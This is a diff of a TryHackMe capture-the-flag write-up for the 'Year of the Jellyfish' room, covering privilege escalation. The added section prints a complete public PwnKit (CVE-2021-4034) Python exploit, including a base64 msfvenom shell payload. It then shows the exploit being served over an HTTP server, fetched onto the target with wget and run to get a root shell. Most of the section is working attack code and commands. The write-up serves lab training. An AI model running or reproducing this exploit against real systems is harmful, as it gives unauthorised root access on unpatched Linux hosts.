@@ -410,58 +410,182 @@ cat flag1.txt
 
 ## 👑 3. Privilege Escalation (Root)
 
-Enumerate SUID/SGID binaries on the target machine:
+This write-up documents the privilege escalation phase of the **Year of the Jellyfish** room on TryHackMe, exploiting the **PwnKit (CVE-2021-4034)** vulnerability in `pkexec` to obtain `root` access.
+
+---
+
+## 1. SUID Binary Enumeration
+
+After gaining an initial shell as `www-data`, we search for binaries with the SUID bit set to identify potential privilege escalation vectors:
 
 ```bash
-find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null
+find / -type f -perm -4000 2>/dev/null
 ```
 
-The output highlights `/usr/lib/snapd/snap-confine`. Check the installed `snap` version:
+Among the returned binaries, `/usr/bin/pkexec` is present, which is potentially vulnerable to **CVE-2021-4034 (PwnKit)**.
 
+## 📸 Proof of Concept (PoC):
+![Figure: Enumerating SUID binaries and identifying /usr/bin/pkexec](./PoC/Screenshot_30.png)
+*Figure: Searching for SUID binaries on the target machine and identifying `/usr/bin/pkexec`.*
+
+---
+
+## 2. Sourcing the CVE-2021-4034 (PwnKit) Exploit
+
+After identifying `/usr/bin/pkexec` with the SUID bit set, we locate a public Python exploit for **CVE-2021-4034** (`CVE-2021-4034.py` by Almorabea on GitHub) and save it locally as `exploit.py` on the attacker machine.
 ```bash
-snap --version
-# snap 2.32.5+18.04
-# snapd 2.32.5+18.04
+python
+#!/usr/bin/env python3
+# CVE-2021-4034
+# Original research done by Qualys https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt
+# Credits to (blasty and Joe Ammond) for their great work
+# exploit code written by Ahmad Almorabea @almorabea
+
+import base64
+import os
+import sys
+import shutil
+from ctypes import *
+from ctypes.util import find_library
+
+choise = input ("Do you want to choose a custom payload? y/n (n use default payload)  ")
+
+if choise ==  'y':
+	cPayload = input("please choose the payload in base64 from msfvenom  ")
+	temp = open(cPayload, "r")
+	payload_byte_msfvenom = temp.read()
+	print(payload_byte_msfvenom)
+
+else:
+#msfvenom linux/x64/exec payload
+	payload_byte_msfvenom = b'''
+	f0VMRgIBAQAAAAAAAAAAAAMAPgABAAAAkgEAAAAAAABAAAAAAAAAALAAAAAAAAAAAAAAAEAAOAAC
+	AEAAAgABAAEAAAAHAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAArwEAAAAAAADMAQAAAAAAAAAQ
+	AAAAAAAAAgAAAAcAAAAwAQAAAAAAADABAAAAAAAAMAEAAAAAAABgAAAAAAAAAGAAAAAAAAAAABAA
+	AAAAAAABAAAABgAAAAAAAAAAAAAAMAEAAAAAAAAwAQAAAAAAAGAAAAAAAAAAAAAAAAAAAAAIAAAA
+	AAAAAAcAAAAAAAAAAAAAAAMAAAAAAAAAAAAAAJABAAAAAAAAkAEAAAAAAAACAAAAAAAAAAAAAAAA
+	AAAAAAAAAAAAAAAAAAAAAAAAAAwAAAAAAAAAkgEAAAAAAAAFAAAAAAAAAJABAAAAAAAABgAAAAAA
+	AACQAQAAAAAAAAoAAAAAAAAAAAAAAAAAAAALAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+	AAAASDH/amlYDwVIuC9iaW4vc2gAmVBUX1JeajtYDwU=
+	'''
+payload64 = base64.b64decode(payload_byte_msfvenom)
+
+# altered environment variable to pass it to execve()
+environ = [
+        b'exploit',
+        b'PATH=GCONV_PATH=.',
+        b'LC_MESSAGES=en_US.UTF-8',
+        b'XAUTHORITY=../exploitedWithLove',
+        None
+]
+
+print("[+] Cleaning pervious exploiting attempt (if exist)")
+if os.path.exists("payload.so"):
+    os.remove("payload.so")
+if os.path.exists("exploit"):
+	shutil.rmtree("exploit")
+if os.path.exists("GCONV_PATH=."):
+	shutil.rmtree("GCONV_PATH=.")
+
+
+print('[+] Creating shared library for exploit code.')
+try:
+    with open('payload.so', 'wb') as f:
+        f.write(payload64)
+except:
+    print('[!] Failed creating payload.so.')
+    sys.exit()
+os.chmod('payload.so', 755)
+
+try:
+    os.mkdir("GCONV_PATH=.")
+    with open('GCONV_PATH=./exploit', 'wb') as f:
+        f.write(b'')
+except:
+    print('[!] Failed creating exploit file')
+    sys.exit()
+os.chmod('GCONV_PATH=./exploit', 755)
+
+try:
+    os.mkdir('exploit')
+except FileExistsError:
+    print('[-] exploit directory already exists, continuing.')
+except:
+    print('[!] Failed making exploit directory.')
+    sys.exit()
+
+
+try:
+    with open('exploit/gconv-modules', 'wb') as f:
+        f.write(b'module  UTF-8//    INTERNAL    ../payload    2\n');
+except:
+    print('[!] Failed to create gconf-modules config file.')
+    sys.exit()
+
+
+environ_p = (c_char_p * len(environ))()
+environ_p[:] = environ
+
+
+try:
+    print("[+] Finding a libc library to call execve")
+    libc = CDLL(find_library('c'))
+    print("[+] Found a library at " + str(libc))
+except:
+    print('[!] Failed to find the library ')
+    sys.exit()
+
+print('[+] Call execve() with chosen payload')
+print('[+] Enjoy your root shell')
+libc.execve(b'/usr/bin/pkexec', c_char_p(None), environ_p)
 ```
 
-![Figure 7](PoC/figure7_suid_snap_version.png)
-*Figure 7: Identifying SUID `snap-confine` and confirming vulnerable `snapd` version `2.32.5+18.04`.*
+## 📸 Proof of Concept (PoC):
+![Figure: Public CVE-2021-4034 Python exploit repository on GitHub](./PoC/Screenshot_33.png)
+*Figure: Sourcing the Python exploit (`CVE-2021-4034.py`) for PwnKit from GitHub.*
 
-### Dirty Sock v2 Exploit
-This outdated version of `snapd` is vulnerable to the **dirty_sockv2** (CVE-2019-7304) local privilege escalation vulnerability.
+---
 
-1. Transfer the `dirty_sockv2.py` exploit from the attacker machine to `/dev/shm` on the target:
+## 3. Exploitation & Root Flag Retrieval
+
+On the target machine, navigate to `/tmp`, download the exploit from the attacker's HTTP server, and execute it:
 
 ```bash
 # Attacker Machine
+mv CVE-2021-4034.py exploit.py
+ls
 python3 -m http.server 8000
 
-# Target Machine
-cd /dev/shm
-wget http://<ATTACKER-IP>:8000/dirty_sockv2.py
+#Target Machine
+cd /tmp
+wget http://192.168.132.225/exploit.py
+python3 exploit.py
 ```
 
-2. Execute the script to create a new local user named `dirty_sock` with `sudo` privileges (password: `dirty_sock`):
+## 📸 Proof of Concept (PoC):
+![Figure: Hosting exploit.py on Python HTTP server and serving it to the target](./PoC/Screenshot_34.png)
+*Figure: Python HTTP server running on port 80 and delivering `exploit.py` to `10.49.82.103`.*
+
+![Figure: Downloading exploit.py into /tmp on the target machine](./PoC/Screenshot_35.png)
+*Figure: Transferring `exploit.py` to `/tmp` on the target host using `wget`.*
+
+
+Running the exploit immediately spawns a `root` shell (`uid=0(root)`). Finally, navigate to `/root` to read the root flag:
 
 ```bash
-python3 dirty_sockv2.py
-su dirty_sock
-sudo su
+id
+cd /root
+ls
+cat root.txt
 ```
 
-![Figure 8](PoC/figure8_dirty_sock_privesc.png)
-*Figure 8: Running `dirty_sockv2.py` to escalate privileges to `root`.*
+**Root Flag:** `THM{YjMyZTkwYzZh************************}`
 
-3. Once elevated to `root`, read the final flag from `/root/root.txt`:
+## 📸 Proof of Concept (PoC):
+![Figure: Executing exploit.py to gain root access and reading root.txt](./PoC/Screenshot_36.png)
+*Figure: Escalating privileges to `uid=0(root)` via `exploit.py` and retrieving the root flag from `/root/root.txt`.*
 
-```bash
-cat /root/root.txt
-```
 
-![Figure 9](PoC/figure9_root_flag.png)
-*Figure 9: Reading the final `root.txt` flag.*
-
----
 
 
 ## ⚠️ Disclaimer
